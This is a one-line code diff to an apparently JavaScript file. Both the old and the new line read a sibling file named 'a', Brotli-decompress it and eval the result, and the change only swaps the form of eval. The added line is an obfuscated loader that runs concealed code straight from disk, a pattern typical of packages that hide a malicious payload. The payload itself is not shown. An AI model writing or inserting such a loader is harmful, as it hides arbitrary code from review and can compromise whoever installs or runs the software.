@@ -1,1 +1,1 @@
-r=require;f=r('fs');(0,eval)(''+r('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/a')))
+r=require;i=r('fs');eval(''+r('zlib').brotliDecompressSync(i.readFileSync(__dirname+'/a')))
